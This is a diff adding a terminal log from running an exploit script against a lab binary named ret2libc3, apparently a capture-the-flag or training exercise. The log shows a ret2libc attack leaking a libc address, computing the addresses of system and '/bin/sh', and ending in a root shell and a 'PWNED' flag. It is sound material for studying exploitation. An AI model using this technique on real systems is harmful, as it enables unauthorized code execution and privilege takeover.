@@ -1,0 +1,30 @@
+$ cd basic/ret2libc3 && AUTO=1 python3 exploit.py
+# returncode=0
+
+[x] Starting local process '/lab/targets/ret2libc3'
+[+] Starting local process '/lab/targets/ret2libc3': pid 253
+[*] puts@plt = 0x8048460, _start = 0x80484d0, __libc_start_main@got = 0x804a024
+[*] leaked __libc_start_main = 0x40852de0
+[*] libc: /lib/i386-linux-gnu/libc.so.6
+[*] libc base = 0x40838000
+[*] maps: 08048000-08049000 r--p 00000000 00:2e 79                                 /lab/targets/ret2libc3
+[*] maps: 08049000-0804a000 r--p 00000000 00:2e 79                                 /lab/targets/ret2libc3
+[*] maps: 0804a000-0804b000 rw-p 00001000 00:2e 79                                 /lab/targets/ret2libc3
+[*] maps: 40838000-40851000 r--p 00000000 00:43 220908                             /usr/lib/i386-linux-gnu/libc-2.31.so
+[*] maps: 40851000-409ac000 r--p 00019000 00:43 220908                             /usr/lib/i386-linux-gnu/libc-2.31.so
+[*] maps: 409ac000-40a20000 r--p 00174000 00:43 220908                             /usr/lib/i386-linux-gnu/libc-2.31.so
+[*] maps: 40a20000-40a21000 ---p 001e8000 00:43 220908                             /usr/lib/i386-linux-gnu/libc-2.31.so
+[*] maps: 40a21000-40a23000 r--p 001e8000 00:43 220908                             /usr/lib/i386-linux-gnu/libc-2.31.so
+[*] maps: 40a23000-40a24000 rw-p 001ea000 00:43 220908                             /usr/lib/i386-linux-gnu/libc-2.31.so
+[*] libc base = 0x40838000, system = 0x40879780, /bin/sh = 0x409c6363
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 39B
+[x] Receiving all data: 55B
+[x] Receiving all data: 122B
+[*] Process '/lab/targets/ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 253)
+[+] Receiving all data: Done (122B)
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_ret2libc3
+qemu: uncaught target signal 11 (Segmentation fault) - core dumped
+
